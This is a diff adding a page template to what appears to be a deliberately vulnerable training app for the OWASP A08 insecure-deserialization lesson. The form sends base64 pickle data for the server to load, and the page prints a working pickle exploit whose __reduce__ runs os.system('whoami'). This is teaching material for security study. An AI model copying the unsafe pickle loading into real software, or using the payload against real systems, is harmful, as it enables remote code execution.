@@ -1,0 +1,59 @@
+{% extends "base.html" %}
+{% block title %}Insecure Deserialization{% endblock %}
+{% block a08_active %}active{% endblock %}
+{% block content %}
+<div class="vuln-tag">⚠️ A08 — INSECURE DESERIALIZATION (pickle)</div>
+<h1>Load User Preferences</h1>
+<p class="text-dim" style="margin-bottom:1.5rem;">The server accepts base64-encoded pickle data and deserializes it. This can lead to Remote Code Execution.</p>
+
+<div class="grid-2">
+  <div class="attack-panel">
+    <div class="card-header">💥 SEND PICKLE PAYLOAD</div>
+    <form method="POST">
+      <label>BASE64-ENCODED PICKLE DATA</label>
+      <textarea name="prefs" rows="4" placeholder="Paste a base64-encoded pickle payload here">{{ request.form.get('prefs', '') }}</textarea>
+      <button type="submit" class="btn btn-attack">Load Preferences</button>
+    </form>
+    {% if result %}
+    <div class="result-panel" style="margin-top:1rem;">
+      <div class="card-header">RESULT</div>
+      <pre>{{ result }}</pre>
+    </div>
+    {% endif %}
+  </div>
+
+  <div class="explain-panel" style="margin:0;">
+    <div class="card-header">🧠 GENERATE A PAYLOAD</div>
+    <p>Run this Python locally to generate a safe preferences object:</p>
+    <pre>python3 -c "
+import pickle, base64
+
+safe = {'theme': 'dark', 'lang': 'en'}
+payload = base64.b64encode(
+    pickle.dumps(safe)
+).decode()
+print(payload)"</pre>
+    {% if payload_example %}
+    <div style="margin-top:0.75rem;">
+      <div style="font-family:var(--font-mono);font-size:0.7rem;color:var(--text-dim);margin-bottom:0.3rem;">SAFE EXAMPLE (auto-generated):</div>
+      <div style="background:var(--bg3);border:1px solid var(--border);border-radius:4px;padding:0.75rem;font-family:var(--font-mono);font-size:0.75rem;word-break:break-all;color:var(--green);">{{ payload_example }}</div>
+      <button onclick="document.querySelector('textarea').value='{{ payload_example }}'" class="btn btn-ghost" style="margin-top:0.5rem;font-size:0.75rem;">Use This Payload</button>
+    </div>
+    {% endif %}
+    <div style="margin-top:1rem;">
+      <div style="font-family:var(--font-mono);font-size:0.7rem;color:var(--red);margin-bottom:0.3rem;">MALICIOUS PAYLOAD (run locally only!):</div>
+      <pre style="font-size:0.75rem;color:var(--red);">python3 -c "
+import pickle, base64, os
+
+class Exploit(object):
+    def __reduce__(self):
+        return (os.system, ('whoami',))
+
+print(base64.b64encode(
+    pickle.dumps(Exploit())
+).decode())"</pre>
+    </div>
+  </div>
+</div>
+<a href="/vuln/a08" class="btn btn-green" style="margin-top:1rem;">📖 Learn About A08 →</a>
+{% endblock %}
